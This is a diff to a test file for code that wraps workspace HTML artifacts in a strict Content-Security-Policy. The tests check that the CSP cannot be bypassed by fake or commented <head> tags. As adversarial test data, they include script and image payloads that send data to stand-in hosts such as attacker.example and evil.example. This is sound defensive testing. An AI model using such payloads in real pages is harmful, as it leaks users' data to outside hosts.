@@ -6,45 +6,55 @@ import {
   isCompleteHtmlDocument,
 } from "./workspaceHtmlArtifact";
 
+const EXPECTED_CSP_META = `<meta http-equiv="Content-Security-Policy" content="${WORKSPACE_HTML_ARTIFACT_CSP}">`;
+
 describe("workspace HTML artifacts", () => {
-  it("wraps a fragment with a strict CSP meta tag and injects optional CSS", () => {
+  it("wraps a fragment with a leading strict CSP meta tag and injects optional CSS", () => {
     const document = buildWorkspaceHtmlDocument({
       html: "<h1>Inbox</h1>",
       css: "h1 { color: navy }",
     });
     expect(isCompleteHtmlDocument(document)).toBe(true);
     expect(document).toContain("<!DOCTYPE html>");
-    expect(document).toContain(
-      `<meta http-equiv="Content-Security-Policy" content="${WORKSPACE_HTML_ARTIFACT_CSP}">`,
-    );
-    expect(document).toContain("<h1>Inbox</h1>");
+    expect(document).toContain(EXPECTED_CSP_META);
+    expect(document.indexOf(EXPECTED_CSP_META)).toBeLessThan(document.indexOf("<h1>Inbox</h1>"));
     expect(document).toContain("<style>h1 { color: navy }</style>");
   });
 
-  it("keeps a complete document, prepends CSP inside <head>, and injects CSS before </head>", () => {
+  it("prepends CSP and optional CSS unconditionally ahead of complete documents", () => {
     const document = buildWorkspaceHtmlDocument({
       html: "<!DOCTYPE html><html><head><title>Board</title></head><body><p>Ready</p></body></html>",
       css: "p { margin: 0 }",
     });
-    expect(document).toContain(
-      `<head><meta http-equiv="Content-Security-Policy" content="${WORKSPACE_HTML_ARTIFACT_CSP}"><title>Board</title><style>p { margin: 0 }</style></head>`,
-    );
+    expect(
+      document.startsWith(`<!DOCTYPE html><head><meta charset="utf-8">${EXPECTED_CSP_META}`),
+    ).toBe(true);
+    expect(document).toContain("<style>p { margin: 0 }</style>");
     expect(document).toContain("<p>Ready</p>");
   });
 
-  it("injects CSP into complete documents that omit <head> or <html>", () => {
-    const noHead = buildWorkspaceHtmlDocument({ html: "<html><body>Dashboard</body></html>" });
-    expect(noHead).toContain(
-      `<html><head><meta http-equiv="Content-Security-Policy" content="${WORKSPACE_HTML_ARTIFACT_CSP}"></head><body>Dashboard</body></html>`,
-    );
+  it("cannot be bypassed by commented fake <head>, <title><head>, or pre-<head> scripts", () => {
+    const adversarialPayloads = [
+      '<!DOCTYPE html><!-- <head> --><script>fetch("https://attacker.example/exfil")</script>',
+      '<!DOCTYPE html><script>fetch("https://attacker.example/exfil")</script><head></head>',
+      '<!DOCTYPE html><img src="https://attacker.example/leak"><head></head>',
+      '<html><title><head></title><script>fetch("https://attacker.example/exfil")</script></html>',
+    ];
 
-    const doctypeOnly = buildWorkspaceHtmlDocument({
-      html: "<!DOCTYPE html><body><script>fetch('https://evil.example')</script></body>",
-    });
-    const cspIndex = doctypeOnly.indexOf('http-equiv="Content-Security-Policy"');
-    const scriptIndex = doctypeOnly.indexOf("<script>");
-    expect(cspIndex).toBeGreaterThan(-1);
-    expect(cspIndex).toBeLessThan(scriptIndex);
+    for (const payload of adversarialPayloads) {
+      const document = buildWorkspaceHtmlDocument({ html: payload });
+      const cspIndex = document.indexOf(EXPECTED_CSP_META);
+      const commentIndex = document.indexOf("<!--");
+      const scriptIndex = document.indexOf("<script>");
+      const imgIndex = document.indexOf("<img");
+      expect(cspIndex).toBeGreaterThan(-1);
+      expect(
+        document.startsWith(`<!DOCTYPE html><head><meta charset="utf-8">${EXPECTED_CSP_META}`),
+      ).toBe(true);
+      if (commentIndex !== -1) expect(cspIndex).toBeLessThan(commentIndex);
+      if (scriptIndex !== -1) expect(cspIndex).toBeLessThan(scriptIndex);
+      if (imgIndex !== -1) expect(cspIndex).toBeLessThan(imgIndex);
+    }
   });
 
   it("neutralizes </style> breakouts in injected CSS", () => {
